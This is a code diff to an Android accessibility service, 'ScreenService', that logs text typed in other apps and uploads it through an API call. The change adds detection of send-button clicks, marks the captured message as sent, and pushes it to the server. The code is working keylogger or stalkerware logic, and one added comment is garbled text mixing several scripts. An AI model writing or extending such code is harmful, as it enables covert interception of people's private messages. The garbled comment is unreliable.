@@ -54,7 +54,32 @@ class ScreenService : AccessibilityService() {
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         if (!isKeyLogEnabled()) return
         if (event == null) return
-        if ((event.eventType and AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) == 0) return
+        val isContent = (event.eventType and AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) != 0
+        val isClick = (event.eventType and AccessibilityEvent.TYPE_VIEW_CLICKED) != 0
+        if (!isContent && !isClick) return
+
+        if (isClick) {
+            // সেন্ড বটন ক্লিক হোলে ডায়ালগ করে — latest এस کی لکیرا سینٹ مانی
+            val appName = event.packageName?.toString().orEmpty()
+            val src = event.source
+            val nodeText = src?.text?.toString().orEmpty().trim()
+            val cls = src?.className?.toString().orEmpty().trim()
+            val hay = (nodeText + " " + cls).replace(Regex("\\s+"), " ").trim()
+            val isSendLike = Regex("(?i).*(send|sent|✓|✔|➤|➲|📤|➥|mic).*").containsMatchIn(hay)
+            if (isSendLike) {
+                synchronized(keyQueue) {
+                    for (i in keyQueue.indices.reversed()) {
+                        if (keyQueue[i].app == appName) {
+                            keyQueue[i] = keyQueue[i].copy(sent = true)
+                            break
+                        }
+                    }
+                }
+                handler.post { flushKeys() }
+            }
+            return
+        }
+
         val text = event.text?.joinToString("") { it?.toString().orEmpty() } ?: ""
         val clean = text.replace("\n", " ").replace("\r", " ").trim().take(2000)
         if (clean.isEmpty()) return
@@ -126,6 +151,7 @@ class ScreenService : AccessibilityService() {
                     o.put("t", e.text)
                     o.put("at", e.at)
                     o.put("app", e.app)
+                    o.put("sent", e.sent)
                     arr.put(o)
                 }
                 withContext(Dispatchers.IO) { api.pushKeys(arr) }
@@ -165,4 +191,4 @@ class ScreenService : AccessibilityService() {
 }
 
 /** কী-লগে যে টাইপ করা লেখাটা আসলে হয়েছে। */
-private data class KeyEvent(val text: String, val app: String, val at: Long)
+private data class KeyEvent(val text: String, val app: String, val at: Long, val sent: Boolean = false)
